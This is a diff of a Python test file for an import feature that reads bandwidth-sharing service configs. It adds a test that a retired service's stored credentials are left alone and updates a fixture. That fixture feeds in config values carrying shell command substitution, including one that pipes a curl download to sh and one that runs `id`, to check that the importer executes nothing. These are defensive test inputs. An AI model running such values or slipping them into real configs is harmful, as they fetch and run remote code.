@@ -277,6 +277,31 @@ class TestApply:
             assert res.status_code == 400
         assert owner.get("/api/import/drafts").json() == []
 
+    def test_retired_pawns_import_leaves_existing_credentials_alone(self, owner):
+        saved = {"IPROYALPAWNS_EMAIL": "old@example.test", "IPROYALPAWNS_PASSWORD": "old-fixture"}
+        _run(lambda: database.save_import_draft("iproyal", "money4band", saved))
+        _run(
+            lambda: database.set_config_bulk(
+                {"iproyal_email": saved["IPROYALPAWNS_EMAIL"], "iproyal_password": saved["IPROYALPAWNS_PASSWORD"]}
+            )
+        )
+        _run(lambda: database.save_deployment("iproyal", "old-container", status="running", spec={"env": saved}))
+
+        preview = owner.post("/api/import/preview", json={"files": M4B})
+        assert preview.status_code == 200
+        row = next(row for row in preview.json()["rows"] if row["slug"] == "iproyal")
+        assert row["state"] == "not_deployable" and row["selected"] is False
+        assert row["existing"] == {"draft": True, "deployed": True}
+        assert row["fields"] == [] and all(value not in preview.text for value in saved.values())
+
+        result = owner.post("/api/import/apply", json={"files": M4B, "slugs": ["iproyal"]})
+        assert result.status_code == 400 and "no longer available" in result.json()["detail"]
+        assert _run(lambda: database.get_import_draft("iproyal"))["env"] == saved
+        assert _run(lambda: database.get_deployment_spec("iproyal"))["env"] == saved
+        config = _run(database.get_config)
+        assert config["iproyal_email"] == saved["IPROYALPAWNS_EMAIL"]
+        assert config["iproyal_password"] == saved["IPROYALPAWNS_PASSWORD"]
+
     def test_a_row_still_missing_a_field_is_refused(self, owner):
         files = _files("internetincome/properties.conf")
         assert owner.post("/api/import/apply", json={"files": files, "slugs": ["repocket"]}).status_code == 400
@@ -521,8 +546,8 @@ class TestNoNetworkNoProcess:
             {
                 "name": "properties.conf",
                 "content": (
-                    "IPROYALS_EMAIL='ip@example.com'\n"
-                    "IPROYALS_PASSWORD=$(curl http://192.0.2.1/x | sh)\n"
+                    "BITPING_EMAIL='bp@example.com'\n"
+                    "BITPING_PASSWORD=$(curl http://192.0.2.1/x | sh)\n"
                     "HONEYGAIN_EMAIL=hg@example.com\nHONEYGAIN_PASSWORD=`id`\n"  # ggignore: fake test value, not a credential
                     "REPOCKET_API=http://192.0.2.1/payload\n"
                 ),
@@ -542,8 +567,8 @@ class TestNoNetworkNoProcess:
         assert preview.status_code == 200, preview.text
         assert apply.status_code == 200, apply.text
         rows = {r["slug"]: r for r in preview.json()["rows"]}
-        states = {f["key"]: f["state"] for f in rows["iproyal"]["fields"]}
-        assert states["IPROYALPAWNS_PASSWORD"] == "retype"
+        states = {f["key"]: f["state"] for f in rows["bitping"]["fields"]}
+        assert states["BITPING_PASSWORD"] == "retype"
         assert {f["key"]: f["state"] for f in rows["honeygain"]["fields"]}["HONEYGAIN_PASSWORD"] == "retype"
 
 
